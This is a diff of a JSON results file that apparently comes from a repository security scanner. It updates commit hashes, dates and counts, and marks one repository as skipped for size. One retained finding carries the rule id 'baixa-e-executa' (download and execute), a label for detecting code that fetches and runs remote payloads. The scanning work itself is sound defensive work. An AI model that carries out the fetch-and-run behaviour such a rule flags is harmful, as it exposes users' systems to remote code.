     "firstRead": "2026-12-25",
     "checkedAt": "2026-12-25",
     "regras": 6,
@@ -30793,15 +31111,14 @@
     },
     "findings": [],
     "changes": {
-     "from": "51fb2d7f802bff3241c13639ce2cbd5730de269a",
+     "from": "3dd9d36273c0473a70315889d9f33ba0d13859b8",
      "at": "2026-12-25",
      "findings": [],
-     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 0,
+     "added": 1,
      "removed": 0,
      "scripts": [],
      "access": {
@@ -33754,19 +34071,6 @@
   },
   "thedotmack/claude-mem": {
    "checkedAt": "2026-12-25",
-   "commit": "fc8bce38de0d36d6ac1d154faaf1f839c625b773",
-   "regras": 6,
-   "files": 1500,
-   "filesSha256": "d0810bbf8cf6956ad77b6db08e032e8d9cd459c29650a519ba8fd4b0fe7091e6",
-   "reading": {
-    "large": 12,
-    "overLimit": 145,
-    "binaries": 0,
-    "otherSource": 201,
-    "links": 0,
-    "submodules": 0,
-    "lfs": 0
-   },
    "findings": [
     {
      "id": "baixa-e-executa",
@@ -34050,7 +34354,10 @@
       "hooks": []
      }
     }
-   }
+   },
+   "regras": 6,
+   "skipped": "size",
+   "skippedAt": "2026-12-25"
   },
   "upscayl/upscayl": {
    "checkedAt": "2026-12-25",
